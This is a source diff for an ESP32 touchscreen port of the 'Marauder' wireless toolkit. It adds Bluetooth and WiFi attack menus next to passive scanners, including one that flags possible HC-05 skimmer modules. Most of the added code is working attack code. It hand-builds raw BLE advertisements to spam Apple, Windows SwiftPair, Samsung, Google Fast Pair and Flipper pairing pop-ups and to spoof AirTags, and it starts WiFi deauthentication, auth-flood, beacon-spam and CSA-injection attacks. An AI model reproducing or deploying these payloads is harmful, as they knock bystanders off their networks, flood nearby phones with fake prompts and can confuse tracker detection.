@@ -3,12 +3,24 @@
 #include <Arduino.h>
 #include <NimBLEDevice.h>
 #include <lvgl.h>
+#include <string.h>
 
 #include "../../ui/ui.h"
 #include "../../ui/screens.h"
 #include "../ui/marauder_ui.h"
+#include "marauder_wifi_scan.h"
 
 extern "C" bool marauder_time_sync_busy();
+
+extern WiFiScan wifi_scan_obj;
+extern LinkedList<AccessPoint>* access_points;
+extern LinkedList<Station>*     stations;
+extern LinkedList<ProbeReqSsid>* probe_req_ssids;
+
+extern "C" {
+    extern uint8_t esp_base_mac_addr[6];
+    esp_err_t esp_base_mac_addr_set(const uint8_t *mac);
+}
 
 namespace {
 
@@ -17,7 +29,11 @@ constexpr size_t kMaxVisibleBleDevices = 20;
 enum class AppView {
     main_menu,
     bluetooth_menu,
+    bluetooth_attacks,
     bluetooth_results,
+    wifi_menu,
+    wifi_attacks,
+    wifi_results,
 };
 
 enum class BleScanState {
@@ -26,15 +42,40 @@ enum class BleScanState {
 };
 
 enum class BleScanMode {
+    // Passive scans (own NimBLE scan path)
     all,
     airtag,
     flipper,
     meta,
+    skimmer,
+    // Active attacks (wifi_scan_obj path)
+    sour_apple,
+    apple_juice,
+    swiftpair,
+    samsung,
+    google,
+    flipper_spam,
+    spam_all,
+    airtag_spoof,
 };
 
 enum class WiFiScanState {
     idle,
     running,
+};
+
+enum class WiFiMode {
+    // Passive sniffing
+    ap_scan,
+    station,
+    probe_sniff,
+    deauth_sniff,
+    chan_analyzer,
+    // Active attacks
+    beacon_spam,
+    deauth_attack,
+    auth_flood,
+    csa_attack,
 };
 
 struct BleScanEntry {
@@ -48,8 +89,10 @@ struct MarauderAppState {
     bool initialized = false;
     bool active = false;
     bool ble_initialized = false;
+    bool wifi_setup_done = false;
     AppView view = AppView::main_menu;
     BleScanMode ble_mode = BleScanMode::all;
+    WiFiMode wifi_mode = WiFiMode::ap_scan;
     WiFiScanState wifi_scan_state = WiFiScanState::idle;
     BleScanState ble_scan_state = BleScanState::idle;
     BleScanEntry ble_entries[kMaxVisibleBleDevices];
@@ -66,34 +109,118 @@ public:
 
 MarauderBtScanAllCallbacks bt_callbacks;
 
+bool is_ble_attack(BleScanMode mode) {
+    switch (mode) {
+        case BleScanMode::sour_apple:
+        case BleScanMode::apple_juice:
+        case BleScanMode::swiftpair:
+        case BleScanMode::samsung:
+        case BleScanMode::google:
+        case BleScanMode::flipper_spam:
+        case BleScanMode::spam_all:
+        case BleScanMode::airtag_spoof:
+            return true;
+        default:
+            return false;
+    }
+}
+
+uint8_t wifi_mode_to_constant(WiFiMode mode) {
+    switch (mode) {
+        // WIFI_SCAN_AP_STA uses apSnifferCallbackFull which populates access_points
+        // and stations. WIFI_SCAN_AP only pcap-logs beacons without filling lists.
+        case WiFiMode::ap_scan:       return WIFI_SCAN_AP_STA;
+        case WiFiMode::station:       return WIFI_SCAN_AP_STA;
+        case WiFiMode::probe_sniff:   return WIFI_SCAN_PROBE;
+        case WiFiMode::deauth_sniff:  return WIFI_SCAN_DEAUTH;
+        case WiFiMode::chan_analyzer:  return WIFI_SCAN_CHAN_ANALYZER;
+        case WiFiMode::beacon_spam:   return WIFI_ATTACK_BEACON_SPAM;
+        case WiFiMode::deauth_attack: return WIFI_ATTACK_DEAUTH;
+        case WiFiMode::auth_flood:    return WIFI_ATTACK_AUTH;
+        case WiFiMode::csa_attack:    return WIFI_ATTACK_CSA;
+    }
+    return WIFI_SCAN_OFF;
+}
+
+bool is_wifi_attack(WiFiMode mode) {
+    switch (mode) {
+        case WiFiMode::beacon_spam:
+        case WiFiMode::deauth_attack:
+        case WiFiMode::auth_flood:
+        case WiFiMode::csa_attack:
+            return true;
+        default:
+            return false;
+    }
+}
+
+const char *wifi_mode_title(WiFiMode mode) {
+    switch (mode) {
+        case WiFiMode::ap_scan:       return "AP Scan";
+        case WiFiMode::station:       return "Station Scan";
+        case WiFiMode::probe_sniff:   return "Probe Sniff";
+        case WiFiMode::deauth_sniff:  return "Deauth Sniff";
+        case WiFiMode::chan_analyzer:  return "Chan Scan";
+        case WiFiMode::beacon_spam:   return "Beacon Spam";
+        case WiFiMode::deauth_attack: return "Deauth Attack";
+        case WiFiMode::auth_flood:    return "Auth Flood";
+        case WiFiMode::csa_attack:    return "CSA Attack";
+    }
+    return "WiFi";
+}
+
+const char *wifi_mode_hint(WiFiMode mode) {
+    switch (mode) {
+        case WiFiMode::ap_scan:       return "Sniffing nearby access points";
+        case WiFiMode::station:       return "Sniffing connected stations";
+        case WiFiMode::probe_sniff:   return "Capturing probe requests";
+        case WiFiMode::deauth_sniff:  return "Sniffing deauth frames";
+        case WiFiMode::chan_analyzer:  return "Channel activity analyzer";
+        case WiFiMode::beacon_spam:   return "Spamming random beacon SSIDs";
+        case WiFiMode::deauth_attack: return "WARNING: deauth broadcast";
+        case WiFiMode::auth_flood:    return "WARNING: auth frame flood";
+        case WiFiMode::csa_attack:    return "WARNING: CSA frame injection";
+    }
+    return "WiFi";
+}
+
+
 const char *ble_mode_title(BleScanMode mode) {
     switch (mode) {
-        case BleScanMode::all:
-            return "BT All";
-        case BleScanMode::airtag:
-            return "AirTag";
-        case BleScanMode::flipper:
-            return "Flipper";
-        case BleScanMode::meta:
-            return "Meta";
+        case BleScanMode::all:          return "BT All";
+        case BleScanMode::airtag:       return "AirTag";
+        case BleScanMode::flipper:      return "Flipper";
+        case BleScanMode::meta:         return "Meta";
+        case BleScanMode::skimmer:      return "Skimmer";
+        case BleScanMode::sour_apple:   return "Sour Apple";
+        case BleScanMode::apple_juice:  return "Apple Juice";
+        case BleScanMode::swiftpair:    return "SwiftPair";
+        case BleScanMode::samsung:      return "Samsung Spam";
+        case BleScanMode::google:       return "Google Spam";
+        case BleScanMode::flipper_spam: return "Flipper Spam";
+        case BleScanMode::spam_all:     return "Spam All";
+        case BleScanMode::airtag_spoof: return "AirTag Spoof";
     }
-
     return "Bluetooth";
 }
 
 const char *ble_mode_hint(BleScanMode mode) {
     switch (mode) {
-        case BleScanMode::all:
-            return "Nearby BLE advertisements";
-        case BleScanMode::airtag:
-            return "Apple Find My style beacons";
-        case BleScanMode::flipper:
-            return "Flipper advertising pattern";
-        case BleScanMode::meta:
-            return "Meta and Ray-Ban devices";
+        case BleScanMode::all:          return "Nearby BLE advertisements";
+        case BleScanMode::airtag:       return "Apple Find My style beacons";
+        case BleScanMode::flipper:      return "Flipper advertising pattern";
+        case BleScanMode::meta:         return "Meta and Ray-Ban devices";
+        case BleScanMode::skimmer:      return "HC-03/05/06 skimmer devices";
+        case BleScanMode::sour_apple:   return "Spamming Apple pairing popups";
+        case BleScanMode::apple_juice:  return "Spamming Apple Juice popups";
+        case BleScanMode::swiftpair:    return "Spamming Windows SwiftPair";
+        case BleScanMode::samsung:      return "Spamming Samsung pairing";
+        case BleScanMode::google:       return "Spamming Google device pairing";
+        case BleScanMode::flipper_spam: return "Spamming Flipper Zero ads";
+        case BleScanMode::spam_all:     return "Spamming all BLE device types";
+        case BleScanMode::airtag_spoof: return "Spoofing AirTag advertisement";
     }
-
-    return "Bluetooth scan";
+    return "Bluetooth";
 }
 
 void set_hidden(lv_obj_t *obj, bool hidden) {
@@ -198,6 +325,11 @@ bool looks_like_meta(const NimBLEAdvertisedDevice &advertised_device) {
     return company_id == 0xFD5F || company_id == 0xFEB7 || company_id == 0xFEB8 || company_id == 0x0D53;
 }
 
+bool looks_like_skimmer(const NimBLEAdvertisedDevice &advertised_device) {
+    const std::string name = advertised_device.getName();
+    return name == "HC-03" || name == "HC-05" || name == "HC-06";
+}
+
 bool ble_device_matches_mode(const NimBLEAdvertisedDevice &advertised_device) {
     if (app.ble_mode == BleScanMode::all) {
         return true;
@@ -213,60 +345,145 @@ bool ble_device_matches_mode(const NimBLEAdvertisedDevice &advertised_device) {
         return payload_has_flipper_signature(payload);
     }
 
+    if (app.ble_mode == BleScanMode::skimmer) {
+        return looks_like_skimmer(advertised_device);
+    }
+
     return looks_like_meta(advertised_device);
+}
+
+void hide_all_bt_buttons() {
+    set_hidden(app.ui.wifi_scan_button, true);
+    set_hidden(app.ui.bluetooth_button, true);
+    set_hidden(app.ui.bt_all_button, true);
+    set_hidden(app.ui.bt_airtag_button, true);
+    set_hidden(app.ui.bt_flipper_button, true);
+    set_hidden(app.ui.bt_meta_button, true);
+    set_hidden(app.ui.bt_skimmer_button, true);
+    set_hidden(app.ui.bt_attacks_button, true);
+    set_hidden(app.ui.bt_sour_apple_button, true);
+    set_hidden(app.ui.bt_apple_juice_button, true);
+    set_hidden(app.ui.bt_swiftpair_button, true);
+    set_hidden(app.ui.bt_samsung_button, true);
+    set_hidden(app.ui.bt_google_button, true);
+    set_hidden(app.ui.bt_flipper_spam_button, true);
+    set_hidden(app.ui.bt_spam_all_button, true);
+    set_hidden(app.ui.bt_airtag_spoof_button, true);
+}
+
+void hide_all_wifi_buttons() {
+    set_hidden(app.ui.wifi_ap_scan_button,       true);
+    set_hidden(app.ui.wifi_station_button,       true);
+    set_hidden(app.ui.wifi_probe_button,         true);
+    set_hidden(app.ui.wifi_deauth_sniff_button,  true);
+    set_hidden(app.ui.wifi_chan_analyzer_button,  true);
+    set_hidden(app.ui.wifi_scans_attacks_button, true);
+    set_hidden(app.ui.wifi_beacon_spam_button,   true);
+    set_hidden(app.ui.wifi_deauth_attack_button, true);
+    set_hidden(app.ui.wifi_auth_flood_button,    true);
+    set_hidden(app.ui.wifi_csa_button,           true);
+}
+
+void hide_all_action_buttons() {
+    hide_all_bt_buttons();
+    hide_all_wifi_buttons();
 }
 
 void show_main_menu() {
     app.view = AppView::main_menu;
     lv_label_set_text(app.ui.title_label, "Marauder");
+    hide_all_action_buttons();
     set_hidden(app.ui.wifi_scan_button, false);
     set_hidden(app.ui.bluetooth_button, false);
-    set_hidden(app.ui.bt_all_button, true);
-    set_hidden(app.ui.bt_airtag_button, true);
-    set_hidden(app.ui.bt_flipper_button, true);
-    set_hidden(app.ui.bt_meta_button, true);
     set_hidden(app.ui.results_list, false);
     lv_obj_set_pos(app.ui.results_list, 24, 198);
     lv_obj_set_size(app.ui.results_list, 362, 190);
     lv_label_set_text(app.ui.back_label, "Back");
     clear_results();
     add_result_header("Tools");
-    add_result_row("Press WiFi Scan for next migration step");
-    add_result_row("Press Bluetooth to open BLE tools");
+    add_result_row("WiFi: AP/Station/Probe/Deauth/Chan + attacks");
+    add_result_row("Bluetooth: BLE scan and spam attacks");
     set_status("Ready");
 }
 
 void show_bluetooth_menu() {
     app.view = AppView::bluetooth_menu;
     lv_label_set_text(app.ui.title_label, "Bluetooth");
-    set_hidden(app.ui.wifi_scan_button, true);
-    set_hidden(app.ui.bluetooth_button, true);
+    hide_all_action_buttons();
     set_hidden(app.ui.bt_all_button, false);
     set_hidden(app.ui.bt_airtag_button, false);
     set_hidden(app.ui.bt_flipper_button, false);
     set_hidden(app.ui.bt_meta_button, false);
-    set_hidden(app.ui.results_list, false);
-    lv_obj_set_pos(app.ui.results_list, 24, 198);
-    lv_obj_set_size(app.ui.results_list, 362, 190);
+    set_hidden(app.ui.bt_skimmer_button, false);
+    set_hidden(app.ui.bt_attacks_button, false);
+    // Hide the results list — 3 rows of buttons fill the usable area
+    set_hidden(app.ui.results_list, true);
     lv_label_set_text(app.ui.back_label, "Close");
-    clear_results();
-    add_result_header("Bluetooth Tools");
-    add_result_row("Choose a BLE scan mode");
-    set_status("Select a Bluetooth tool");
+    set_status("Scan: All / AirTag / Flipper / Meta / Skimmer    Attacks >>");
+}
+
+void show_bluetooth_attacks() {
+    app.view = AppView::bluetooth_attacks;
+    lv_label_set_text(app.ui.title_label, "BT Attacks");
+    hide_all_action_buttons();
+    set_hidden(app.ui.bt_sour_apple_button, false);
+    set_hidden(app.ui.bt_apple_juice_button, false);
+    set_hidden(app.ui.bt_swiftpair_button, false);
+    set_hidden(app.ui.bt_samsung_button, false);
+    set_hidden(app.ui.bt_google_button, false);
+    set_hidden(app.ui.bt_flipper_spam_button, false);
+    set_hidden(app.ui.bt_spam_all_button, false);
+    set_hidden(app.ui.bt_airtag_spoof_button, false);
+    // Hide the results list — 4 rows of buttons fill the usable area
+    set_hidden(app.ui.results_list, true);
+    lv_label_set_text(app.ui.back_label, "Back");
+    set_status("WARNING: BLE spam attacks. Tap to start.");
 }
 
 void show_bluetooth_results() {
     app.view = AppView::bluetooth_results;
     lv_label_set_text(app.ui.title_label, ble_mode_title(app.ble_mode));
-    set_hidden(app.ui.wifi_scan_button, true);
-    set_hidden(app.ui.bluetooth_button, true);
-    set_hidden(app.ui.bt_all_button, true);
-    set_hidden(app.ui.bt_airtag_button, true);
-    set_hidden(app.ui.bt_flipper_button, true);
-    set_hidden(app.ui.bt_meta_button, true);
+    hide_all_action_buttons();
     set_hidden(app.ui.results_list, false);
     // No action buttons visible — expand list to use the freed space.
-    // Starts just below the status label (y≈145) and reaches near the Stop button (y≈390).
+    lv_obj_set_pos(app.ui.results_list, 24, 145);
+    lv_obj_set_size(app.ui.results_list, 362, 245);
+    lv_label_set_text(app.ui.back_label, "Stop");
+}
+
+void show_wifi_menu() {
+    app.view = AppView::wifi_menu;
+    lv_label_set_text(app.ui.title_label, "WiFi");
+    hide_all_action_buttons();
+    set_hidden(app.ui.wifi_ap_scan_button,       false);
+    set_hidden(app.ui.wifi_station_button,       false);
+    set_hidden(app.ui.wifi_probe_button,         false);
+    set_hidden(app.ui.wifi_deauth_sniff_button,  false);
+    set_hidden(app.ui.wifi_chan_analyzer_button,  false);
+    set_hidden(app.ui.wifi_scans_attacks_button, false);
+    set_hidden(app.ui.results_list, true);
+    lv_label_set_text(app.ui.back_label, "Close");
+    set_status("AP / Station / Probe / Deauth / Chan    Attacks >>");
+}
+
+void show_wifi_attacks() {
+    app.view = AppView::wifi_attacks;
+    lv_label_set_text(app.ui.title_label, "WiFi Attacks");
+    hide_all_action_buttons();
+    set_hidden(app.ui.wifi_beacon_spam_button,   false);
+    set_hidden(app.ui.wifi_deauth_attack_button, false);
+    set_hidden(app.ui.wifi_auth_flood_button,    false);
+    set_hidden(app.ui.wifi_csa_button,           false);
+    set_hidden(app.ui.results_list, true);
+    lv_label_set_text(app.ui.back_label, "Back");
+    set_status("WARNING: active WiFi attack modes. Tap to start.");
+}
+
+void show_wifi_results() {
+    app.view = AppView::wifi_results;
+    lv_label_set_text(app.ui.title_label, wifi_mode_title(app.wifi_mode));
+    hide_all_action_buttons();
+    set_hidden(app.ui.results_list, false);
     lv_obj_set_pos(app.ui.results_list, 24, 145);
     lv_obj_set_size(app.ui.results_list, 362, 245);
     lv_label_set_text(app.ui.back_label, "Stop");
@@ -326,22 +543,420 @@ void stop_ble_scan() {
     }
 }
 
-void start_wifi_scan() {
+// ---------------------------------------------------------------------------
+// Standalone BLE attack helpers (ported from Marauder WiFiScan / Spooks4576)
+// ---------------------------------------------------------------------------
+
+static void ble_set_random_mac() {
+    uint8_t mac[6];
+    mac[0] = 0x02;
+    for (int i = 1; i < 6; ++i) {
+        mac[i] = (uint8_t)random(0, 256);
+    }
+    esp_base_mac_addr_set(mac);
+}
+
+static NimBLEAdvertisementData ble_build_payload(BleScanMode mode) {
+    NimBLEAdvertisementData adv;
+    uint8_t *raw = nullptr;
+    size_t raw_len = 0;
+    uint8_t i = 0;
+
+    switch (mode) {
+        // ---- Apple Sour Apple ----
+        case BleScanMode::sour_apple:
+        case BleScanMode::apple_juice: {
+            if (random(10) > 0) {
+                raw_len = 11;
+                raw = new uint8_t[raw_len];
+                raw[i++] = 0x0A;
+                raw[i++] = 0xFF;
+                raw[i++] = 0x4C;
+                raw[i++] = 0x00;
+                raw[i++] = 0x0F;
+                raw[i++] = 0x05;
+                raw[i++] = 0xC0;
+                const uint8_t types[] = {0x27, 0x09, 0x02, 0x1e, 0x2b, 0x2f, 0x01, 0x06, 0x20};
+                raw[i++] = types[rand() % sizeof(types)];
+                raw[i++] = (uint8_t)random(256);
+                raw[i++] = (uint8_t)random(256);
+                raw[i++] = (uint8_t)random(256);
+            } else {
+                raw_len = 21;
+                raw = new uint8_t[raw_len];
+                raw[i++] = 0x14;
+                raw[i++] = 0xFF;
+                raw[i++] = 0x4C;
+                raw[i++] = 0x00;
+                raw[i++] = 0x07;
+                raw[i++] = 0x0F;
+                raw[i++] = 0x00;
+                const uint16_t device_types[] = {0x0220,0x0F20,0x1320,0x1420,0x0E20,0x0A20,0x0055,0x0C20,0x1120,0x0520,0x1020,0x0920,0x1720,0x1220,0x1620};
+                uint16_t t = device_types[rand() % (sizeof(device_types)/sizeof(device_types[0]))];
+                raw[i++] = (uint8_t)((t >> 8) & 0xFF);
+                raw[i++] = (uint8_t)((t >> 0) & 0xFF);
+                raw[i++] = 0xAC; raw[i++] = 0x90; raw[i++] = 0x85;
+                raw[i++] = 0x75; raw[i++] = 0x94; raw[i++] = 0x65;
+                raw[i++] = (uint8_t)random(256); raw[i++] = (uint8_t)random(256);
+                raw[i++] = (uint8_t)random(256); raw[i++] = (uint8_t)random(256);
+                raw[i++] = (uint8_t)random(256); raw[i++] = 0x00;
+            }
+            adv.addData(raw, raw_len);
+            break;
+        }
+        // ---- SwiftPair ----
+        case BleScanMode::swiftpair: {
+            const char *name_chars = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ";
+            int name_len = random(1, 11);
+            char *name = (char *)malloc(name_len + 1);
+            for (int k = 0; k < name_len; ++k) name[k] = name_chars[rand() % 52];
+            name[name_len] = '\0';
+            raw_len = 7 + name_len;
+            raw = new uint8_t[raw_len];
+            raw[i++] = (uint8_t)(6 + name_len);
+            raw[i++] = 0xFF;
+            raw[i++] = 0x06; raw[i++] = 0x00;
+            raw[i++] = 0x03; raw[i++] = 0x00; raw[i++] = 0x80;
+            memcpy(&raw[i], name, name_len);
+            free(name);
+            adv.addData(raw, raw_len);
+            break;
+        }
+        // ---- Samsung ----
+        case BleScanMode::samsung: {
+            static const uint8_t watch_models[] = {0x1A,0x02,0x03,0x06,0x07,0x08,0x09,0x0B,0x0C,0x11,0x12,0x14,0x16,0x17,0x1C,0x1D,0x20};
+            raw_len = 15;
+            raw = new uint8_t[raw_len];
+            raw[i++] = 14;
+            raw[i++] = 0xFF;
+            raw[i++] = 0x75; raw[i++] = 0x00;
+            raw[i++] = 0x01; raw[i++] = 0x00; raw[i++] = 0x02;
+            raw[i++] = 0x00; raw[i++] = 0x01; raw[i++] = 0x01;
+            raw[i++] = 0xFF; raw[i++] = 0x00; raw[i++] = 0x00;
+            raw[i++] = 0x43;
+            raw[i++] = watch_models[rand() % (sizeof(watch_models))];
+            adv.addData(raw, raw_len);
+            break;
+        }
+        // ---- Google Fast Pair ----
+        case BleScanMode::google: {
+            raw_len = 14;
+            raw = new uint8_t[raw_len];
+            raw[i++] = 3;   raw[i++] = 0x03; raw[i++] = 0x2C; raw[i++] = 0xFE;
+            raw[i++] = 6;   raw[i++] = 0x16; raw[i++] = 0x2C; raw[i++] = 0xFE;
+            raw[i++] = 0x00; raw[i++] = 0xB7; raw[i++] = 0x27;
+            raw[i++] = 2;   raw[i++] = 0x0A;
+            raw[i++] = (uint8_t)((rand() % 120) - 100);
+            adv.addData(raw, raw_len);
+            break;
+        }
+        // ---- Flipper Zero spam ----
+        case BleScanMode::flipper_spam: {
+            char name[6]; name[0] = 'A' + rand() % 26;
+            for (int k = 1; k < 5; ++k) name[k] = 'a' + rand() % 26;
+            name[5] = '\0';
+            raw_len = 31;
+            raw = new uint8_t[raw_len]();
+            raw[i++] = 0x02; raw[i++] = 0x01; raw[i++] = 0x06;
+            raw[i++] = 0x06; raw[i++] = 0x09;
+            memcpy(&raw[i], name, 5); i += 5;
+            raw[i++] = 0x03; raw[i++] = 0x02;
+            raw[i++] = 0x80 + (rand() % 3) + 1;
+            raw[i++] = 0x30;
+            raw[i++] = 0x02; raw[i++] = 0x0A; raw[i++] = 0x00;
+            raw[i++] = 0x05; raw[i++] = 0xFF;
+            raw[i++] = 0xBA; raw[i++] = 0x0F;
+            raw[i++] = 0x4C; raw[i++] = 0x75; raw[i++] = 0x67;
+            raw[i++] = 0x26; raw[i++] = 0xE1; raw[i++] = 0x80;
+            adv.addData(raw, i);
+            break;
+        }
+        // ---- AirTag spoof ----
+        case BleScanMode::airtag_spoof: {
+            // Generic FindMy-compatible beacon (0x4C 0x00 0x12 0x19 ...)
+            raw_len = 31;
+            raw = new uint8_t[raw_len]();
+            raw[i++] = 0x1E; raw[i++] = 0xFF;
+            raw[i++] = 0x4C; raw[i++] = 0x00;
+            raw[i++] = 0x12; raw[i++] = 0x19;
+            raw[i++] = 0x10;
+            // 22 bytes of random public key material
+            for (int k = 0; k < 22; ++k) raw[i++] = (uint8_t)random(256);
+            raw[i++] = 0x00;
+            adv.addData(raw, i);
+            break;
+        }
+        default:
+            break;
+    }
+
+    delete[] raw;
+    return adv;
+}
+
+static void ble_spam_tick(BleScanMode mode) {
+    // Spam All: cycle one payload type per tick
+    static uint8_t spam_all_idx = 0;
+    const BleScanMode spam_all_cycle[] = {
+        BleScanMode::sour_apple,
+        BleScanMode::swiftpair,
+        BleScanMode::samsung,
+        BleScanMode::google,
+        BleScanMode::flipper_spam,
+    };
+
+    BleScanMode payload_mode = mode;
+    if (mode == BleScanMode::spam_all) {
+        payload_mode = spam_all_cycle[spam_all_idx % 5];
+        ++spam_all_idx;
+    }
+
+    ble_set_random_mac();
+    NimBLEDevice::init("");
+    NimBLEServer *server = NimBLEDevice::createServer();
+    NimBLEAdvertising *adv = server->getAdvertising();
+    NimBLEAdvertisementData adv_data = ble_build_payload(payload_mode);
+    adv->setAdvertisementData(adv_data);
+    adv->setConnectableMode(BLE_GAP_CONN_MODE_NON);
+    adv->setMinInterval(0x20);
+    adv->setMaxInterval(0x20);
+    adv->start();
+    delay(20);
+    adv->stop();
+    NimBLEDevice::deinit();
+}
+
+void start_ble_attack(BleScanMode mode) {
     if (app.ble_scan_state == BleScanState::running) {
-        set_status("Bluetooth scan already running");
+        set_status("BLE already active — stop first");
         return;
     }
 
+    app.ble_mode = mode;
+    show_bluetooth_results();
+    clear_results();
+    add_result_header(ble_mode_title(mode));
+    add_result_row(ble_mode_hint(mode));
+    add_result_row("Transmitting...");
+    app.ble_scan_state = BleScanState::running;
+    set_status(ble_mode_title(mode));
+}
+
+void stop_ble_attack() {
+    app.ble_scan_state = BleScanState::idle;
+    if (app.active) {
+        show_bluetooth_attacks();
+    }
+}
+
+static uint32_t attack_packet_count = 0;
+
+void finish_ble_attack() {
+    if (app.ble_scan_state != BleScanState::running) {
+        return;
+    }
+
+    ble_spam_tick(app.ble_mode);
+    ++attack_packet_count;
+
+    char line[80] = {};
+    snprintf(line, sizeof(line), "%s  %lu pkts", ble_mode_title(app.ble_mode), (unsigned long)attack_packet_count);
+    set_status(line);
+}
+
+// ---------------------------------------------------------------------------
+// WiFi results: live render each tick (mirrors finish_ble_scan pattern)
+// ---------------------------------------------------------------------------
+void render_wifi_results() {
+    clear_results();
+    char line[128] = {};
+
+    switch (app.wifi_mode) {
+        case WiFiMode::ap_scan: {
+            add_result_header("Access Points");
+            int n = access_points ? access_points->size() : 0;
+            if (n == 0) {
+                add_result_row("Scanning...");
+            } else {
+                int show = n > 20 ? 20 : n;
+                for (int i = 0; i < show; ++i) {
+                    const AccessPoint &ap_entry = access_points->get(i);
+                    snprintf(line, sizeof(line), "%2d  ch%02d  %4ddBm  %s",
+                             i + 1, ap_entry.channel, ap_entry.rssi,
+                             ap_entry.essid.c_str());
+                    add_result_row(line);
+                }
+            }
+            snprintf(line, sizeof(line), "AP Scan: %d APs", n);
+            set_status(line);
+            break;
+        }
+        case WiFiMode::station: {
+            add_result_header("Stations");
+            // stations are only added when a data frame from a known AP is seen;
+            // show APs count too so user knows the scan is working.
+            int nap = access_points ? access_points->size() : 0;
+            int n = stations ? stations->size() : 0;
+            snprintf(line, sizeof(line), "APs seen: %d", nap);
+            add_result_row(line);
+            if (n == 0) {
+                add_result_row("Waiting for station data frames...");
+            } else {
+                int show = n > 18 ? 18 : n;
+                for (int i = 0; i < show; ++i) {
+                    const Station &sta = stations->get(i);
+                    snprintf(line, sizeof(line),
+                             "%2d  %02X:%02X:%02X:%02X:%02X:%02X  %u pkts",
+                             i + 1,
+                             sta.mac[0], sta.mac[1], sta.mac[2],
+                             sta.mac[3], sta.mac[4], sta.mac[5],
+                             (unsigned)sta.packets);
+                    add_result_row(line);
+                }
+            }
+            snprintf(line, sizeof(line), "Station: %d clients  %d APs", n, nap);
+            set_status(line);
+            break;
+        }
+        case WiFiMode::probe_sniff: {
+            add_result_header("Probe Requests");
+            int n = probe_req_ssids ? probe_req_ssids->size() : 0;
+            if (n == 0) {
+                add_result_row("Listening...");
+            } else {
+                int show = n > 20 ? 20 : n;
+                for (int i = 0; i < show; ++i) {
+                    const ProbeReqSsid &pr = probe_req_ssids->get(i);
+                    snprintf(line, sizeof(line), "%3dx  %s",
+                             (int)pr.requests, pr.essid.c_str());
+                    add_result_row(line);
+                }
+            }
+            snprintf(line, sizeof(line), "Probe: %d SSIDs  mgmt=%lu",
+                     n, (unsigned long)wifi_scan_obj.mgmt_frames);
+            set_status(line);
+            break;
+        }
+        case WiFiMode::deauth_sniff: {
+            add_result_header("Deauth Sniff");
+            snprintf(line, sizeof(line), "Deauth frames:  %lu",
+                     (unsigned long)wifi_scan_obj.deauth_frames);
+            add_result_row(line);
+            snprintf(line, sizeof(line), "EAPOL frames:   %lu",
+                     (unsigned long)wifi_scan_obj.eapol_frames);
+            add_result_row(line);
+            snprintf(line, sizeof(line), "Mgmt total:     %lu",
+                     (unsigned long)wifi_scan_obj.mgmt_frames);
+            add_result_row(line);
+            snprintf(line, sizeof(line), "Data total:     %lu",
+                     (unsigned long)wifi_scan_obj.data_frames);
+            add_result_row(line);
+            snprintf(line, sizeof(line), "Deauth Sniff: %lu frames",
+                     (unsigned long)wifi_scan_obj.deauth_frames);
+            set_status(line);
+            break;
+        }
+        case WiFiMode::chan_analyzer: {
+            add_result_header("Channel Activity");
+            for (int ch = 1; ch <= 13; ++ch) {
+                snprintf(line, sizeof(line), "ch%02d  %3u",
+                         ch, (unsigned)wifi_scan_obj.channel_activity[ch - 1]);
+                add_result_row(line);
+            }
+            set_status("Channel Analyzer active");
+            break;
+        }
+        case WiFiMode::beacon_spam: {
+            add_result_header("Beacon Spam");
+            snprintf(line, sizeof(line), "Beacons sent: %lu",
+                     (unsigned long)wifi_scan_obj.beacon_frames);
+            add_result_row(line);
+            add_result_row("Spamming random SSIDs...");
+            snprintf(line, sizeof(line), "Beacon Spam: %lu pkts",
+                     (unsigned long)wifi_scan_obj.beacon_frames);
+            set_status(line);
+            break;
+        }
+        case WiFiMode::deauth_attack: {
+            add_result_header("Deauth Attack");
+            snprintf(line, sizeof(line), "Deauth pkts: %lu",
+                     (unsigned long)wifi_scan_obj.deauth_frames);
+            add_result_row(line);
+            add_result_row("Broadcasting deauth to all...");
+            snprintf(line, sizeof(line), "Deauth: %lu",
+                     (unsigned long)wifi_scan_obj.deauth_frames);
+            set_status(line);
+            break;
+        }
+        case WiFiMode::auth_flood: {
+            add_result_header("Auth Flood");
+            snprintf(line, sizeof(line), "Mgmt pkts: %lu",
+                     (unsigned long)wifi_scan_obj.mgmt_frames);
+            add_result_row(line);
+            add_result_row("Flooding auth frames...");
+            set_status("Auth Flood running");
+            break;
+        }
+        case WiFiMode::csa_attack: {
+            add_result_header("CSA Attack");
+            snprintf(line, sizeof(line), "Mgmt pkts: %lu",
+                     (unsigned long)wifi_scan_obj.mgmt_frames);
+            add_result_row(line);
+            add_result_row("Injecting CSA frames...");
+            set_status("CSA Attack running");
+            break;
+        }
+    }
+}
+
+void stop_wifi_scan() {
+    if (app.wifi_scan_state != WiFiScanState::running) {
+        return;
+    }
+    wifi_scan_obj.StopScan(wifi_mode_to_constant(app.wifi_mode));
+    app.wifi_scan_state = WiFiScanState::idle;
+    if (app.active) {
+        show_wifi_menu();
+    }
+}
+
+void start_wifi_mode(WiFiMode mode) {
+    if (app.ble_scan_state == BleScanState::running) {
+        set_status("Stop BLE first");
+        return;
+    }
     if (marauder_time_sync_busy()) {
         set_status("WiFi busy: NTP sync in progress");
         return;
     }
 
+    // One-time hardware init: allocates all linked lists, inits WiFi/BLE hw.
+    if (!app.wifi_setup_done) {
+        wifi_scan_obj.RunSetup();
+        app.wifi_setup_done = true;
+    }
+
+    // Clear stale data from any previous scan mode so results start fresh.
+    if (access_points)    access_points->clear();
+    if (stations)         stations->clear();
+    if (probe_req_ssids)  probe_req_ssids->clear();
+    wifi_scan_obj.mgmt_frames   = 0;
+    wifi_scan_obj.data_frames   = 0;
+    wifi_scan_obj.deauth_frames = 0;
+    wifi_scan_obj.eapol_frames  = 0;
+    wifi_scan_obj.beacon_frames = 0;
+
+    app.wifi_mode = mode;
+    show_wifi_results();
     clear_results();
-    add_result_header("WiFi");
-    add_result_row("Pending migration to Marauder core");
-    set_status("WiFi tools still use placeholder UI");
+    add_result_header(wifi_mode_title(mode));
+    add_result_row(wifi_mode_hint(mode));
+    if (is_wifi_attack(mode)) {
+        add_result_row("WARNING: active attack running");
+    }
     app.wifi_scan_state = WiFiScanState::running;
+    wifi_scan_obj.StartScan(wifi_mode_to_constant(mode));
+    set_status(wifi_mode_title(mode));
 }
 
 void start_ble_scan(BleScanMode mode) {
@@ -388,7 +1003,11 @@ void start_ble_scan(BleScanMode mode) {
 }
 
 void finish_wifi_scan() {
-    app.wifi_scan_state = WiFiScanState::idle;
+    if (app.wifi_scan_state != WiFiScanState::running) {
+        return;
+    }
+    wifi_scan_obj.main(millis());
+    render_wifi_results();
 }
 
 void finish_ble_scan() {
@@ -423,8 +1042,33 @@ void finish_ble_scan() {
 
